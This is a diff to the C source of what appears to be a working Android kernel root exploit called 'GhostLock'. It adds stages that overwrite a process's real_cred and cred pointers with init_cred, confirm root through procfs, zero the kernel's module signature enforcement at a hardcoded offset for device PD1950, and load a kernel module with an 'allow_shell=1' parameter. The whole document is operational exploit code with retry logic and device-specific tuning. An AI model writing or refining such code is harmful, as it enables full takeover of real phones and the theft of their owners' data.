@@ -1348,6 +1348,26 @@ static int selinux_enforcing(void)
     return (b[0] == '0') ? 0 : 1;
 }
 
+/* Real UID as reported from task->real_cred via procfs.  After a real_cred
+ * stage lands this shows 0 while getuid() (task->cred) still shows 2000. */
+static int proc_real_uid(void)
+{
+    char buf[1024];
+    int fd = open("/proc/self/status", O_RDONLY);
+    ssize_t n;
+    if (fd < 0) return -1;
+    n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0) return -1;
+    buf[n] = 0;
+    {
+        char *p = strstr(buf, "\nUid:");
+        if (!p) p = strstr(buf, "Uid:");
+        if (!p) return -1;
+        return atoi(p + 4);
+    }
+}
+
 static int run_stage(uint64_t pc, uint64_t right);
 
 /* One full GhostLock stage: create the dangling waiter and trigger the
@@ -1616,7 +1636,10 @@ int main(int argc, char **argv)
          * current->cred for a non-thread child, so the child has
          * cred == real_cred with uid 0 and can commit_creds/setresuid/exec
          * without tripping BUG_ON(cred != real_cred). */
-        {
+        /* PD1950 keeps selinux_state in a read-only image mapping.  The
+         * alioth r1 store faults there and panics, so modes 51/52 skip it and
+         * let the module's late-load path run under the kernel domain. */
+        if (g_probe == 28 || g_probe == 29 || g_probe == 30 || g_probe == 31) {
             int attempt, ok = 0;
             for (attempt = 0; attempt < 3 && !ok; attempt++) {
                 mark("r1-start");
@@ -1633,6 +1656,31 @@ int main(int argc, char **argv)
             }
             if (!ok) { mark("r1-give-up"); return 3; }
         }
+        if (g_probe == 51 || g_probe == 52) {
+            /* Same first stage as the proven fullroot mode: replace the
+             * objective credentials before touching ->cred, otherwise the
+             * subjective/objective mismatch destabilises the kernel.
+             * Verify via procfs and retry until task->real_cred really is
+             * init_cred (reported real uid 0) before touching ->cred. */
+            int attempt, ok = 0;
+            for (attempt = 0; attempt < 3 && !ok; attempt++) {
+                char mb[32];
+                snprintf(mb, sizeof(mb), "realcred-att%d", attempt + 1); mark(mb);
+                if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_REAL_CRED)) {
+                    mark("realcred-failed");
+                    return 3;
+                }
+                mark("realcred-done");
+                if (proc_real_uid() == 0) {
+                    ok = 1;
+                    mark("realcred-verified");
+                } else {
+                    mark("realcred-miss");
+                }
+            }
+            if (!ok) { mark("realcred-give-up"); return 3; }
+            ms(150);
+        }
         {
             int attempt, ok = 0;
             for (attempt = 0; attempt < 3 && !ok; attempt++) {
@@ -1640,11 +1688,25 @@ int main(int argc, char **argv)
                     mark("r2-failed"); return 3;
                 }
                 mark("r2-done");
-                if (geteuid() == 0) { ok = 1; mark("r2-verified"); }
+                if (syscall(SYS_geteuid) == 0) { ok = 1; mark("r2-verified"); }
                 else mark("r2-noeffect-retry");
             }
             show_ids("after-r2(geteuid must be 0)");
             if (!ok) { mark("r2-give-up"); return 4; }
+        }
+        if (g_probe == 51 || g_probe == 52) {
+            /* With both cred pointers equal to init_cred, turn off the
+             * compile-time module signature requirement.  Zero-write shape:
+             * parent_color=target-8, rb_right=0 => *(target)=0, no collateral.
+             * sig_enforce is at text+0x23ecc18 on PD1950. */
+            mark("r1-skipped-rodata");
+            mark("sigzero-start");
+            if (run_stage(g_text + OFF_SIG_ENFORCE - 8, 0)) {
+                mark("sigzero-stage-fail");
+                return 3;
+            }
+            mark("sigzero-done");
+            ms(500);
         }
         if (g_probe == 31) {
             int attempt, ok = 0;
@@ -1688,7 +1750,7 @@ int main(int argc, char **argv)
                         }
                     }
                     if (g_probe == 52)
-                        snprintf(params, sizeof(params), "kln=0x%llx level=3",
+                        snprintf(params, sizeof(params), "kln=0x%llx level=3 allow_shell=1",
                                  (unsigned long long)(g_text + OFF_KALLSYMS_LOOKUP_NAME));
                     /* only readable while the sysctl is off; see klog_save() */
                     dmesg_unrestrict();
